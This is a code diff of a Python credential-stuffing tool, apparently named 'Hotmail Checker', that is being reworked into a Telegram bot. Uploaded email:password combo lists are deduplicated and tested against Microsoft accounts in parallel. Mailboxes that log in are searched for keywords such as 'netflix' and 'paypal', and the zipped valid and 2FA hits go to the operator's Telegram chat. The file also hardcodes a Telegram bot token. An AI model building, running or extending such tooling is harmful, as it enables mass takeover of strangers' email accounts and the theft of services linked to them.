@@ -1,4 +1,4 @@
-# hotmail_checker.py — Railway / CLI uyumlu
+# main.py — Railway + Telegram bot, multi-scan, dedup
 # xensar
 import random
 import re
@@ -15,13 +15,13 @@ from urllib.parse import quote, unquote
 import requests
 
 # ---- AYARLAR ----
-COMBO_FILE = "combos.txt"
 THREADS = 10
 KEYWORDS = ""
 # -----------------
 
-RESULTS_PATH = Path("/tmp/octohit")
-ZIP_PATH = Path("/tmp/octohit_zips")
+TMP_PATH = Path("/tmp/octohit")
+COMBO_DIR = TMP_PATH / "combos"
+ZIP_PATH = TMP_PATH / "zips"
 LOCK = threading.Lock()
 COUNTERS = {"valid": 0, "bad": 0, "error": 0, "hit": 0, "2fa": 0, "done": 0, "total": 0}
 T_START = time.time()
@@ -31,6 +31,7 @@ RUNNING = threading.Event()
 HIT_LIST = []
 TWOFA_LIST = []
 VALID_LIST = []
+COMBO_FILES = []  # yüklenen combo dosyaları (Path)
 
 # ---- telegram (sabit) ----
 TG_TOKEN = "8650751018:AAECBCA3Db_A0Aoviv9E_DiKzqauv-bsCm8"
@@ -112,6 +113,22 @@ def tg_send_doc(path, caption=""):
         return None
 
 
+def tg_download(file_id, dest):
+    """Telegram'dan dosya indir."""
+    try:
+        r = requests.get(f"https://api.telegram.org/bot{TG_TOKEN}/getFile", params={"file_id": file_id}, timeout=15)
+        if r.status_code != 200 or not r.json().get("ok"):
+            return False
+        file_path = r.json()["result"]["file_path"]
+        r2 = requests.get(f"https://api.telegram.org/file/bot{TG_TOKEN}/{file_path}", timeout=60)
+        if r2.status_code != 200:
+            return False
+        dest.write_bytes(r2.content)
+        return True
+    except Exception:
+        return False
+
+
 def tg_test():
     if not tg_enabled():
         return False, "token veya chat boş"
@@ -120,13 +137,6 @@ def tg_test():
         if r.status_code != 200 or not r.json().get("ok"):
             return False, "token geçersiz"
         bot_name = r.json().get("result", {}).get("username", "?")
-        r2 = requests.post(
-            f"https://api.telegram.org/bot{TG_TOKEN}/sendMessage",
-            json={"chat_id": TG_CHAT, "text": f"✅ <b>Hotmail Checker</b> bağlandı\nbot: @{bot_name}\nxensar", "parse_mode": "HTML"},
-            timeout=10,
-        )
-        if r2.status_code != 200 or not r2.json().get("ok"):
-            return False, "chat ID hatalı"
         return True, bot_name
     except Exception as e:
         return False, str(e)[:60]
@@ -175,7 +185,7 @@ def status_update_loop():
 
 
 def bot_poll_loop():
-    global TG_POLL_OFFSET
+    global TG_POLL_OFFSET, KEYWORDS, THREADS
     if not tg_enabled():
         return
     try:
@@ -184,6 +194,7 @@ def bot_poll_loop():
             TG_POLL_OFFSET = r["result"][-1]["update_id"]
     except Exception:
         pass
+
     while True:
         try:
             r = tg_api("getUpdates", offset=TG_POLL_OFFSET + 1, timeout=20, limit=10)
@@ -196,25 +207,90 @@ def bot_poll_loop():
                 chat_id = str(msg.get("chat", {}).get("id", ""))
                 if chat_id != TG_CHAT:
                     continue
-                text = (msg.get("text") or "").strip().lower()
-                if text.startswith("/stop"):
+
+                # dosya yükleme
+                if msg.get("document"):
+                    doc = msg["document"]
+                    fname = doc.get("file_name", "combo.txt")
+                    if not fname.endswith(".txt"):
+                        tg_send("⚠️ sadece .txt dosyası")
+                        continue
+                    dest = COMBO_DIR / f"{int(time.time())}_{fname}"
+                    COMBO_DIR.mkdir(parents=True, exist_ok=True)
+                    if tg_download(doc["file_id"], dest):
+                        COMBO_FILES.append(dest)
+                        cnt = len(load_combos(dest))
+                        tg_send(f"✅ <b>{fname}</b> yüklendi — {cnt} combo\nToplam dosya: {len(COMBO_FILES)}\n\n/scan ile tara")
+                    else:
+                        tg_send("✗ indirilemedi")
+                    continue
+
+                text = (msg.get("text") or "").strip()
+                low = text.lower()
+
+                if low.startswith("/start"):
+                    tg_send(
+                        "👋 <b>Hotmail Checker</b>\n\n"
+                        "Combo dosyası (.txt) at → /scan ile tara\n"
+                        "/files — yüklü dosyalar\n"
+                        "/clear — dosyaları sil\n"
+                        "/kw netflix,paypal — keyword\n"
+                        "/threads 15 — thread\n"
+                        "/status — durum\n"
+                        "/stop — durdur + zip"
+                    )
+                elif low.startswith("/files"):
+                    if not COMBO_FILES:
+                        tg_send("📂 yüklü dosya yok")
+                    else:
+                        lines = [f"📂 <b>{len(COMBO_FILES)} dosya:</b>"]
+                        for f in COMBO_FILES:
+                            lines.append(f"  • {f.name} — {len(load_combos(f))} combo")
+                        tg_send("\n".join(lines))
+                elif low.startswith("/clear"):
+                    for f in COMBO_FILES:
+                        try:
+                            f.unlink()
+                        except Exception:
+                            pass
+                    COMBO_FILES.clear()
+                    tg_send("🗑 dosyalar silindi")
+                elif low.startswith("/kw"):
+                    kw = text[3:].strip()
+                    KEYWORDS = kw
+                    if kw:
+                        tg_send(f"🔑 keyword: <code>{kw}</code>")
+                    else:
+                        tg_send("🔑 keyword temizlendi")
+                elif low.startswith("/threads"):
+                    parts = text.split()
+                    if len(parts) < 2:
+                        tg_send(f"thread: {THREADS} (1-30)")
+                        continue
+                    try:
+                        THREADS = max(1, min(30, int(parts[1])))
+                        tg_send(f"⚙️ thread: {THREADS}")
+                    except ValueError:
+                        tg_send("geçersiz sayı")
+                elif low.startswith("/scan"):
+                    if RUNNING.is_set():
+                        tg_send("⚠️ zaten tarama var — /stop")
+                        continue
+                    if not COMBO_FILES:
+                        tg_send("📂 önce combo dosyası at")
+                        continue
+                    threading.Thread(target=run_scan, daemon=True).start()
+                elif low.startswith("/stop"):
                     if RUNNING.is_set():
                         STOP_FLAG.set()
-                        tg_send("🛑 <b>Durduruluyor...</b>\nmevcut iş bitince zip atılacak")
+                        tg_send("🛑 <b>Durduruluyor...</b>")
                     else:
-                        tg_send("⚠️ Aktif tarama yok")
-                elif text.startswith("/status"):
+                        tg_send("⚠️ aktif tarama yok")
+                elif low.startswith("/status"):
                     if RUNNING.is_set():
                         tg_send(status_text())
                     else:
-                        tg_send("⚠️ Aktif tarama yok")
-                elif text.startswith("/help"):
-                    tg_send(
-                        "<b>Komutlar</b>\n"
-                        "/status — durum\n"
-                        "/stop — durdur + zip\n"
-                        "/help — bu mesaj"
-                    )
+                        tg_send("⚠️ aktif tarama yok")
         except Exception:
             time.sleep(3)
 
@@ -225,6 +301,64 @@ def start_bot():
         return
     TG_BOT_THREAD = threading.Thread(target=bot_poll_loop, daemon=True)
     TG_BOT_THREAD.start()
+
+
+def run_scan():
+    """Combo dosyalarını birleştir, dedup, tara."""
+    global T_START, TG_STATUS_MSG_ID
+
+    if not COMBO_FILES:
+        return
+
+    all_lists = [load_combos(f) for f in COMBO_FILES]
+    total_raw = sum(len(l) for l in all_lists)
+    combos = dedup_combos(all_lists)
+    dup_count = total_raw - len(combos)
+
+    if not combos:
+        tg_send("✗ geçerli combo yok")
+        return
+
+    COUNTERS.update({"valid": 0, "bad": 0, "error": 0, "hit": 0, "2fa": 0, "done": 0, "total": len(combos)})
+    HIT_LIST.clear()
+    TWOFA_LIST.clear()
+    VALID_LIST.clear()
+    STOP_FLAG.clear()
+    RUNNING.set()
+    T_START = time.time()
+
+    r = tg_send(status_text())
+    if r and r.get("ok"):
+        TG_STATUS_MSG_ID = r["result"]["message_id"]
+        threading.Thread(target=status_update_loop, daemon=True).start()
+    else:
+        TG_STATUS_MSG_ID = None
+
+    if dup_count:
+        tg_send(f"🧹 dedup: {dup_count} tekrar silindi — {len(combos)} combo taranacak")
+
+    log(f"{C.B}başlıyor{C.R} — {len(combos)} combo · {THREADS} thread", C.CYN)
+
+    with ThreadPoolExecutor(max_workers=THREADS) as pool:
+        futs = [pool.submit(worker, e, p, KEYWORDS) for e, p in combos]
+        for _ in as_completed(futs):
+            pass
+
+    RUNNING.clear()
+
+    reason = "Durduruldu" if STOP_FLAG.is_set() else "Bitti"
+    log(f"{C.B}{reason}{C.R} — valid:{COUNTERS['valid']} bad:{COUNTERS['bad']} 2fa:{COUNTERS['2fa']} hit:{COUNTERS['hit']}", C.CYN)
+
+    if TG_STATUS_MSG_ID:
+        tg_edit(TG_STATUS_MSG_ID, status_text_done(reason))
+    else:
+        tg_send(status_text_done(reason))
+
+    zf = make_zip()
+    if zf:
+        tg_send_doc(zf, caption=f"📦 <b>{reason}</b>\nvalid:{COUNTERS['valid']} · 2fa:{COUNTERS['2fa']} · hit:{COUNTERS['hit']}\nxensar")
+    else:
+        tg_send("📦 Sonuç yok")
 
 
 def substrate_headers(token, cid):
@@ -262,33 +396,19 @@ def build_result(email, pw, domain, status, reason, info=None):
 
 
 def ensure_dirs():
-    for p in (RESULTS_PATH, RESULTS_PATH / "valid", RESULTS_PATH / "hits", ZIP_PATH):
+    for p in (TMP_PATH, TMP_PATH / "valid", TMP_PATH / "hits", ZIP_PATH, COMBO_DIR):
         p.mkdir(parents=True, exist_ok=True)
 
 
 def save(resp):
     ensure_dirs()
     line = f"{resp['email']}:{resp['pw']}\n"
-    info = resp.get("info", {})
-    kw_details = info.get("kw_details", {})
-
-    with open(RESULTS_PATH / "octohit_all.txt", "a", encoding="utf-8") as f:
-        f.write(line)
 
     if resp["status"] == "valid":
-        if kw_details:
-            with open(RESULTS_PATH / "hits" / "hitxensar.txt", "a", encoding="utf-8") as f:
-                f.write(line)
-        else:
-            with open(RESULTS_PATH / "valid" / "hitxensar.txt", "a", encoding="utf-8") as f:
-                f.write(line)
-
-    elif resp["status"] == "2fa":
-        with open(RESULTS_PATH / "valid" / "2faxensar.txt", "a", encoding="utf-8") as f:
+        with open(TMP_PATH / "valid" / "hitxensar.txt", "a", encoding="utf-8") as f:
             f.write(line)
-
-    elif resp["status"] == "bad":
-        with open(RESULTS_PATH / "octohit_bad.txt", "a", encoding="utf-8") as f:
+    elif resp["status"] == "2fa":
+        with open(TMP_PATH / "valid" / "2faxensar.txt", "a", encoding="utf-8") as f:
             f.write(line)
 
 
@@ -563,24 +683,8 @@ def check_account(email, pw, search_q=None):
                             if m and m.group(1):
                                 subject = m.group(1)[:100]
                                 break
-                        date_str = "N/A"
-                        for pat in (
-                            '"DateTimeReceived":"',
-                            '"ReceivedDateTime":"',
-                            '"DateTimeSent":"',
-                            '"SentDateTime":"',
-                            '"DateTimeCreated":"',
-                            '"LastModifiedTime":"',
-                            '"Time":"',
-                            '"SortTime":"',
-                        ):
-                            m = re.search(pat + r'([^"]+)', r.text)
-                            if m and m.group(1):
-                                dm = re.search(r"(\d{4}-\d{2}-\d{2})", m.group(1))
-                                date_str = dm.group(1) if dm else m.group(1)[:10]
-                                break
                         with LOCK:
-                            kw_details[kw] = [{"subject": subject, "date": date_str, "count": total_count}]
+                            kw_details[kw] = [{"subject": subject, "count": total_count}]
                     except Exception:
                         pass
 
@@ -624,7 +728,7 @@ def check_account(email, pw, search_q=None):
     return build_result(email, pw, domain, "error", "oauth failed after retries")
 
 
-def worker(email, pw, search_q, bar_width=28):
+def worker(email, pw, search_q):
     if STOP_FLAG.is_set():
         return None
     res = check_account(email, pw, search_q)
@@ -649,26 +753,6 @@ def worker(email, pw, search_q, bar_width=28):
             COUNTERS["bad"] += 1
         else:
             COUNTERS["error"] += 1
-
-        done = COUNTERS["done"]
-        total = COUNTERS["total"] or 1
-        pct = int(100 * done / total)
-        filled = int(bar_width * done / total)
-        bar = "█" * filled + "░" * (bar_width - filled)
-        elapsed = int(time.time() - T_START)
-        mm, ss = divmod(elapsed, 60)
-
-        line = (
-            f"\r{C.GRY}[{bar}]{C.R} {C.B}{pct:3d}%{C.R} "
-            f"{C.GRN}✓{COUNTERS['valid']}{C.R} "
-            f"{C.RED}✗{COUNTERS['bad']}{C.R} "
-            f"{C.CYN}🔒{COUNTERS['2fa']}{C.R} "
-            f"{C.MAG}◆{COUNTERS['hit']}{C.R} "
-            f"{C.YEL}!{COUNTERS['error']}{C.R} "
-            f"{C.DIM}{mm:02d}:{ss:02d}{C.R}"
-        )
-        sys.stdout.write(line)
-        sys.stdout.flush()
     return res
 
 
@@ -729,84 +813,25 @@ def make_zip():
 
 
 def main():
-    global T_START, TG_STATUS_MSG_ID
-
     banner()
 
     if tg_enabled():
         ok, info = tg_test()
         if ok:
             print(f"{C.GRN}✓ telegram: @{info}{C.R}")
+            tg_send("🚀 <b>Checker başladı</b>\ncombo dosyası at → /scan")
             start_bot()
         else:
             print(f"{C.RED}✗ telegram: {info}{C.R}")
-
-    combos = load_combos(COMBO_FILE)
-    if not combos:
-        log(f"{C.RED}combo yok: {COMBO_FILE}{C.R}")
+            sys.exit(1)
+    else:
+        print(f"{C.RED}telegram ayarı yok{C.R}")
         sys.exit(1)
 
-    COUNTERS.update({"valid": 0, "bad": 0, "error": 0, "hit": 0, "2fa": 0, "done": 0, "total": len(combos)})
-    HIT_LIST.clear()
-    TWOFA_LIST.clear()
-    VALID_LIST.clear()
-    STOP_FLAG.clear()
-    RUNNING.set()
-    T_START = time.time()
-
-    print()
-    log(f"{C.B}başlıyor{C.R} — {len(combos)} combo · {THREADS} thread · xensar", C.CYN)
-    log(f"çıktı: {RESULTS_PATH}", C.DIM)
-    if KEYWORDS:
-        log(f"kelimeler: {KEYWORDS}", C.DIM)
-    print()
-
-    if tg_enabled():
-        r = tg_send(status_text())
-        if r and r.get("ok"):
-            TG_STATUS_MSG_ID = r["result"]["message_id"]
-            threading.Thread(target=status_update_loop, daemon=True).start()
-        else:
-            TG_STATUS_MSG_ID = None
-
-    with ThreadPoolExecutor(max_workers=THREADS) as pool:
-        futs = [pool.submit(worker, e, p, KEYWORDS) for e, p in combos]
-        for _ in as_completed(futs):
-            pass
-
-    RUNNING.clear()
-
-    print("\n")
-    elapsed = int(time.time() - T_START)
-    mm, ss = divmod(elapsed, 60)
-    reason = "Durduruldu" if STOP_FLAG.is_set() else "Bitti"
-    log(
-        f"{C.B}{reason}{C.R} — {C.GRN}valid:{COUNTERS['valid']}{C.R} "
-        f"{C.RED}bad:{COUNTERS['bad']}{C.R} "
-        f"{C.CYN}2fa:{COUNTERS['2fa']}{C.R} "
-        f"{C.MAG}hit:{COUNTERS['hit']}{C.R} "
-        f"{C.YEL}error:{COUNTERS['error']}{C.R} "
-        f"{C.DIM}({mm:02d}:{ss:02d}){C.R}",
-        C.CYN,
-    )
-    log(f"sonuçlar: {RESULTS_PATH}", C.DIM)
-
-    if tg_enabled():
-        if TG_STATUS_MSG_ID:
-            tg_edit(TG_STATUS_MSG_ID, status_text_done(reason))
-        else:
-            tg_send(status_text_done(reason))
-
-        zf = make_zip()
-        if zf:
-            tg_send_doc(
-                zf,
-                caption=f"📦 <b>{reason}</b>\nvalid:{COUNTERS['valid']} · 2fa:{COUNTERS['2fa']} · hit:{COUNTERS['hit']}\nxensar",
-            )
-            log(f"zip gönderildi: {zf.name}", C.GRN)
-        else:
-            tg_send("📦 Sonuç yok — zip oluşturulmadı")
+    while True:
+        time.sleep(60)
 
 
 if __name__ == "__main__":
     main()
+          
